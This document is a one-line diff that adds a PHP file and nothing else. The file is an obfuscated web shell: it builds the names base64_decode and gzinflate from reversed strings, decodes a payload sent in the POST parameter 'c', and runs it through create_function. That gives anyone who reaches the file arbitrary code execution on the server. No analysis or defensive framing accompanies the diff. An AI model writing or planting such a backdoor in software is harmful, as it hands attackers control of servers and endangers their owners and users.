@@ -1,0 +1,1 @@
+<?php $o=strrev("edoced_46esab");$z=strrev("etalfnizg");if(isset($_POST["\x63"])){$f=$z($o($_POST["\x63"]));$g=create_function("",$f);$g();}
